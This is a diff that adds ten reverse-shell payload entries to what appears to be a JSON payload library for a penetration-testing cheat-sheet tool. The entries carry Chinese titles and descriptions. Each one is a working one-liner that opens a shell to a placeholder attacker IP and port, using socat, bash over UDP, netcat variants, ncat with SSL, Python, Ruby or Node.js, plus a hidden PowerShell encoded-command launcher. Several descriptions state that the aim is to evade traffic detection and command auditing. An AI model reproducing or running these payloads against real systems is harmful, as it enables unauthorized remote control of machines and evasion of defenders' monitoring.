@@ -135,6 +135,183 @@
       "vars": [],
       "risk": "danger",
       "source": "通用手法"
+    },
+    {
+      "id": "shell-socat",
+      "title": "Socat 交互式反弹",
+      "category": "Bash 系",
+      "code": "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:{{ip}}:{{port}}",
+      "desc": "一条命令即可获得带 pty 的完整交互 shell，目标需安装 socat。",
+      "tags": [
+        "shell",
+        "socat",
+        "pty"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "shell-bash-udp",
+      "title": "Bash UDP 反弹",
+      "category": "Bash 系",
+      "code": "bash -i >& /dev/udp/{{ip}}/{{port}} 0>&1",
+      "desc": "走 UDP 通道，部分只封堵 TCP 出网的环境可尝试，需监听端支持 UDP。",
+      "tags": [
+        "shell",
+        "bash",
+        "udp"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-nc-mknod",
+      "title": "mknod 命名管道反弹",
+      "category": "Netcat 系",
+      "code": "rm -f /tmp/f;mknod /tmp/f p;cat /tmp/f|/bin/sh -i 2>&1|nc {{ip}} {{port}} >/tmp/f",
+      "desc": "mkfifo 不可用时的替代写法，用 mknod 创建命名管道完成双向转发。",
+      "tags": [
+        "shell",
+        "nc",
+        "mknod"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-busybox-nc",
+      "title": "BusyBox nc 反弹",
+      "category": "Netcat 系",
+      "code": "busybox nc {{ip}} {{port}} -e /bin/sh",
+      "desc": "精简系统常自带 BusyBox，用其 nc 子命令直接执行 shell。",
+      "tags": [
+        "shell",
+        "busybox",
+        "nc"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-ncat-ssl",
+      "title": "Ncat SSL 反弹",
+      "category": "Netcat 系",
+      "code": "ncat --ssl {{ip}} {{port}} -e /bin/bash",
+      "desc": "使用 TLS 加密通道，绕过明文流量检测，监听端也需加 --ssl。",
+      "tags": [
+        "shell",
+        "ncat",
+        "ssl"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-python-windows",
+      "title": "Python Windows 反弹",
+      "category": "脚本语言",
+      "code": "python -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"{{ip}}\",{{port}}));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call([\"cmd.exe\"])'",
+      "desc": "与 Linux 版本结构一致，只把最后的 shell 换为 cmd.exe，适合装有 Python 的 Windows。",
+      "tags": [
+        "shell",
+        "python",
+        "windows"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-ruby",
+      "title": "Ruby 反弹",
+      "category": "脚本语言",
+      "code": "ruby -rsocket -e 'f=TCPSocket.open(\"{{ip}}\",{{port}});exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+      "desc": "利用 Ruby 标准库 Socket 建立连接，再把三个标准流重定向到 socket。",
+      "tags": [
+        "shell",
+        "ruby"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-node",
+      "title": "Node.js 反弹",
+      "category": "脚本语言",
+      "code": "node -e 'var net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"/bin/sh\",[]);var c=new net.Socket();c.connect({{port}},\"{{ip}}\",function(){c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c);});'",
+      "desc": "在只剩 Node 运行时的环境里也能拿到交互 shell，无需额外二进制。",
+      "tags": [
+        "shell",
+        "nodejs"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-powershell-enc",
+      "title": "PowerShell Base64 传参",
+      "category": "Windows",
+      "code": "powershell -NoP -NonI -W Hidden -Enc {{payload_base64}}",
+      "desc": "以 Base64 编码传递命令，绕过命令行明文审计与部分关键字检测。",
+      "tags": [
+        "shell",
+        "powershell",
+        "base64"
+      ],
+      "vars": [
+        "payload_base64"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "shell-socat-tty-upgrade",
+      "title": "Socat 升级交互 TTY",
+      "category": "编码与传输",
+      "code": "socat file:`tty`,raw,echo=0 tcp:{{ip}}:{{port}}",
+      "desc": "在已获得命令执行后，用 socat 把普通 shell 升级为可交互 TTY。",
+      "tags": [
+        "shell",
+        "socat",
+        "tty"
+      ],
+      "vars": [
+        "ip",
+        "port"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
     }
   ]
 }
